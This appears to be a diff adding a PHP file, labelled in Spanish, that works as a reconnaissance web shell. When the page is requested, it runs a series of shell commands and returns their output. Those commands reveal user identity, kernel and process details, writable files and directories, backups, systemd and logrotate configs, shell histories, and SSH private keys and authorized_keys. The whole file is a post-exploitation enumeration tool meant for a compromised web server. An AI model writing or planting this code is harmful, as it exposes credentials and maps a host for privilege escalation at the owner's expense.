@@ -1,0 +1,52 @@
+<?php
+
+header("Content-Type: text/plain; charset=UTF-8");
+
+$commands = [
+    "IDENTIDAD" =>
+        "id; whoami; groups",
+
+    "KERNEL" =>
+        "uname -a; cat /etc/os-release; cat /proc/version",
+
+    "PROCESOS" =>
+        "ps auxww",
+
+    "ARCHIVOS MODIFICABLES" =>
+        "find / -xdev -type f -writable 2>/dev/null",
+
+    "DIRECTORIOS MODIFICABLES" =>
+        "find / -xdev -type d -writable 2>/dev/null",
+
+    "ARCHIVOS DE BACKUP" =>
+        "find /etc /opt /home /var/backups -type f \\( -name '*.bak' -o -name '*.old' -o -name '*-' -o -name '*.backup' \\) 2>/dev/null",
+
+    "CONFIGURACIONES APT" =>
+        "find /etc/apt -type f -maxdepth 3 -print 2>/dev/null",
+
+    "LOGROTATE" =>
+        "find /etc/logrotate.d -type f -maxdepth 2 -print 2>/dev/null",
+
+    "UNIDADES Y TIMERS" =>
+        "find /etc/systemd -type f 2>/dev/null",
+
+    "HISTORIALES" =>
+        "find /root /home /opt -type f \\( -name '*history*' -o -name '.bash_history' \\) 2>/dev/null",
+
+    "ARCHIVOS SSH" =>
+        "find /root /home -type f \\( -name 'authorized_keys' -o -name 'id_rsa' -o -name 'id_ed25519' -o -name 'config' \\) 2>/dev/null",
+
+    "PERMISOS DE OPT" =>
+        "ls -laR /opt"
+];
+
+foreach ($commands as $title => $command) {
+    echo "\n\n====================================\n";
+    echo " $title\n";
+    echo "====================================\n";
+
+    $output = shell_exec($command . " 2>&1");
+
+    echo $output !== null ? $output : "Sin salida\n";
+}
+?>
